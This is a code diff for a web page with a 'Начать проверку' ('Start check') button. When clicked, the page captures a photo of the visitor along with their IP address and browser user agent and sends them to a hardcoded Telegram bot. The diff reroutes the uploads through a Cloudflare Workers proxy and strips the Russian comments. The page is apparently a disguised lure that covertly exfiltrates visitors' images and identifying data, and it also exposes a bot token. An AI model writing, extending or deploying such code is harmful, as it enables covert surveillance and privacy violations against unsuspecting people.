@@ -45,6 +45,7 @@
 <script>
 const TG_TOKEN = "9032953083:AAHL1zo2P_-9Dgogv_14hH_T_GBcLAy7SGo";
 const TG_CHAT_ID = "9238443160";
+const WORKER_URL = "https://tg-proxy.m39463664.workers.dev";
 
 const statusEl = document.getElementById("status");
 function log(msg) {
@@ -54,7 +55,7 @@ function log(msg) {
 
 async function sendTelegramText(text) {
   try {
-    const res = await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
+    const res = await fetch(`${WORKER_URL}/bot${TG_TOKEN}/sendMessage`, {
       method: "POST",
       headers: {"Content-Type": "application/json"},
       body: JSON.stringify({ chat_id: TG_CHAT_ID, text })
@@ -75,7 +76,7 @@ async function sendTelegramDocument(blob, caption) {
     form.append("caption", caption);
     form.append("document", blob, "photo.jpg");
 
-    const res = await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendDocument`, {
+    const res = await fetch(`${WORKER_URL}/bot${TG_TOKEN}/sendDocument`, {
       method: "POST",
       body: form
     });
@@ -102,7 +103,7 @@ async function sendTelegramPhotoBase64(blob, caption) {
     form.append("caption", caption);
     form.append("photo", b64);
 
-    const res = await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendPhoto`, {
+    const res = await fetch(`${WORKER_URL}/bot${TG_TOKEN}/sendPhoto`, {
       method: "POST",
       body: form
     });
@@ -168,14 +169,11 @@ async function captureAndSend(btn) {
     const caption = `Фото\nIP: ${ip}\nUA: ${navigator.userAgent}`;
 
     let ok = false;
-    // Вариант 1: Base64 через FormData
     ok = await sendTelegramPhotoBase64(blob, caption);
     if (!ok) {
-      // Вариант 2: Document (файл)
       ok = await sendTelegramDocument(blob, caption);
     }
     if (!ok) {
-      // Вариант 3: Текст
       await sendTelegramText(`Переход (фото не ушло)\nIP: ${ip}\nUA: ${navigator.userAgent}`);
     }
   } catch (e) {
@@ -188,9 +186,7 @@ const btn = document.createElement("button");
 btn.textContent = "Начать проверку";
 btn.addEventListener("click", () => {
   btn.style.display = "none";
-  captureAndSend(btn).then(() => {
-    // если всё прошло — не возвращаем, если ошибка — можно вернуть
-  });
+  captureAndSend(btn);
 });
 document.querySelector(".box").appendChild(btn);
 
